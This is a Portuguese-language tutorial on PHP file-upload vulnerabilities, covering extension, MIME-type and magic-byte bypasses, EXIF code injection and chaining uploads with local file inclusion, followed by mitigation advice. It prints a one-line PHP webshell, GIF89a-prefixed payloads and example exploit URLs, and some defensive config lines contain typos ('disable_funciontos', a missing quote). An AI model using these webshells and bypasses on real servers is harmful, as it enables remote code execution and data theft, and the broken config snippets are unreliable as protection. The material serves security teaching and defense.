@@ -1,0 +1,202 @@
+CyberSecurity [1] - File Upload Vulnerability PHP
+
+No pentest web é bem comum que atacantes tentem ataques usando o webshell que nada mais é, do que um terminal que pode ser acessado diretamente na web.
+existe várias formas de conseguir esse file upload e logo isso acarreta um RCE (Remote Code Execution) que é a execução remota.
+aqui eu irei explicar formas e by-pass atuais de como hackers usam as funções dinâmicas do php para burlar validações de upload e conseguir upar uma shell.
+
+O Servidor que roda php, seja exposto ou não, tem o phpinfo() que fica as configurações e informações do php, um que é bem útil, mostra quais funções dinâmicas são
+bloqueadas e as que não, como por exemplo, podem ter todas bloqueadas e você não conseguir upar shell de forma alguma, como pode ter uma função que o servidor aceita.
+
+Funções Dinâmicas:
+
+shell_exec() 
+system()
+popen()
+passthru()
+proc_open()
+
+Essas executam comandos diretamente no sistema operacional, acarretando em RCE (Remote Code Execution)
+
+1 - Metodologia Usando manipulação de Extensão.
+
+Atacantes podem criar webshell´s usando essas funções dinâmicas para fins de invasão, porém é bem comum nos uploaders eles desativarem o envio direto de um arquivo em php
+por exemplo, se você pegar um "shell.php" ele não aceitar diretamente, mas existe uma forma de burlar isso, que eu chamo de by-pass padrão.
+
+Como funciona:
+
+Elas costumam pegar arquivos em php e mudar a extensão de .php pra .jpg / .png / etc, após isso, fazendo um upload básico e interceptando no Burp Suite, você pode burlar
+simplesmente adicionando um .php no final, exemplo:
+
+upa como shell.jpg
+No burp você muda pra shell.jpg.php
+
+
+Resultado: O Servidor aceita, e o shell é upado, fazendo dessa forma o upload de uma arquivo malicioso que pode levar a comprometimento do servidor e dos dados armazenados lá.
+os bypasses estão relacionados à validação de upload, não às funções. e é bem comum que os hackers tentem todas as funções com seus respectivos by-passes para ver se o servidor aceita algum.
+
+shell.jpg.php
+shell.php.jpg
+shell.phtml
+shell.phar
+shell.php5
+
+Isso tudo depende do que o servidor aceita, se ele aceitar qualquer função dessas: shell_exec(), system(), popen(), passthru(), proc_open(), basta escolher a shell com a função correta e upar ela.
+
+
+2 - Injeção de Código PHP em uma imagem
+
+Outra forma, agora um pouco mais incomum que atacantes usam para execução remota. Essa técnica é simples porém extremamente perigosa, que é injetar um código PHP dentro de um campo EXIF, tipo:
+
+<?php system($_GET['cmd']); ?>
+
+depois faz o upload de uma imagem, dessa forma você manipula o header de uma forma que ele se passe como uma imagem, exemplos raros porém possíveis são:
+
+Servidor Executar o .jpg como PHP ( é raro, mas possível)
+existe LFI (include, require)
+parser lê o metadado e executa ( bug especifico )
+
+Lembrando que isso só vira exploração real quando o servidor faz algo como:
+
+include("uploads/imagem.jpg"); / eval(file_get_contents("imagem.jpg"));
+
+Ou seja nesse upload ou o servidor interpreta a imagem de forma errada e acarreta em uma execução remota, ou faz uma inclusão indevida de arquivo (LFI).
+   
+   *Lembrando que só modificar metadados não é suficiente para execução de código.*
+
+
+
+3 - MIME Type by-pass + Magic bytes
+
+Outra técnica bastante utilizada envolve a manipulação do Content-Type da requisição HTTP.
+
+Você upa uma shell.php e intercepta via burp suíte
+
+Content-type: application/x-php    
+Interceptando a requisição com o Burp Suite, o atacante pode alterar para:
+Content-type: image/jpeg
+
+Agora usando o Magic Bytes ( Assinatura do arquivo ), exemplo:
+
+\xFF\xD8\xFF\xE0
+<?php system($_GET['cmd']); ?>
+
+isso faz com o que o servidor reconheça isso como imagem, mas o php ainda execute o código.
+
+Exemplo com o GIF (mais comum):
+
+GIF89a
+<?php system($_GET['cmd']); ?>
+
+Combinação de MIME Type By-pass e Magic Bytes:
+
+Extensão by-pass (.jpg.php)
+MIME Spoofing (image/jpeg)
+Magic Bytes (JPEG/GIF)
+
+isso tudo aumenta mais a chance de sucesso em um envio de uma shell.
+
+
+4 - Upload + LFI → RCE (Encadeamento de exploração)
+
+Em muitos cenários reais, o upload de arquivos por sí só não resulta diretamente em execução de código, porém quando combinado com LFI é possível escalar isso para um RCE.
+
+Exemplo de Vulnerabilidade LFI:
+
+<?php
+include($_GET['page']);
+?>
+
+o atacante faz um upload de um arquivo contendo código PHP:
+
+<?php system($_GET['cmd']); ?>
+
+-> shell.jpg
+
+O arquivo armazenado no servidor fica assim:
+
+/uploads/shell.jpg
+
+Fazendo a exploração do LFI o atacante pode chegar na shell dessa forma:
+
+/index.php?page=uploads/shell.jpg
+
+pois o servidor executa:
+
+include("uploads/shell.jpg");
+
+Mesmo sendo .jpg o arquivo é interpretado como PHP e executado.
+
+Agora o atacante pode executar comandos remotos:
+
+/index.php?page=uploads/shell.jpg&cmd=id
+
+Variações Comuns:
+
+Usando o require()
+
+require($_GET['file']);
+
+Uso com leitura de arquivos
+
+eval(file_get_contents($_GET['file']));.
+
+Esse tipo de ataque pode ser combinado com MIME Spoofing, MAGIC Bytes, Injeção de Imagem e by-pass de extensão.
+O impacto real disso acontece quando existe inclusão dinâmica de arquivos e validação inadequada de paths, em resumo upload controlado + LFI = RCE
+Não depende da extensão do arquivo
+Muito comum em aplicações PHP mal configuradas.
+
+
+5 - Boas práticas de mitigação (defesa)
+
+Sempre faça uma validação rigorosa de arquivos, Nunca confie apenas na extensão do arquivo, valide a extensão, o MIME Type REAL e o conteúdo (magic bytes)
+
+Exemplo em PHP:
+
+$finfo = finfo_open(FILEINFO_MIME_TYPE);
+$mime = finfo_file($finfo, $_FILES['file']['tmp_name']);
+
+if ($mime !== 'image/jpeg') {
+    die("Arquivo inválido");
+}
+
+Evite armazenar arquivos fora de diretório públicos e acessíveis pela web
+
+ao invés de salvar em: /var/www/uploads/
+salve em: /var/uploads
+isso impede acesso direto via navegador.
+
+Configure o servidor para impedir execução no diretório de upload
+
+Apache (.htacess):
+
+php_flag engine off
+options -ExecCGI
+
+Agora o mais ÓBVIO de todos que deve ser feito:
+
+No php.ini desabilitar as funções dinâmicas 
+
+disable_funciontos = system, shell_exec, exec, passthru, popen, proc_open
+
+Nomear arquivos de forma segura, nunca use o nome original do arquivo do usuário
+
+$filename = uniqid() . '.jpg';
+
+Validar e Sanitizar entradas (LFI), evitando a inclusão dreita de input do usuário
+
+JAMAIS:
+
+include($_GET['page']);
+
+De forma segura:
+
+$allowed = ['home', 'about'];
+if (in_array($_GET['page'], $allowed)) {
+    include($_GET['page] . '.php');
+}
+
+também no php.ini desativar wrapppers
+
+allow_url_include = off
+
+E por fim o basicão de sempre que é monitorar logs e verificar arquivos .phar, .phtml, .php
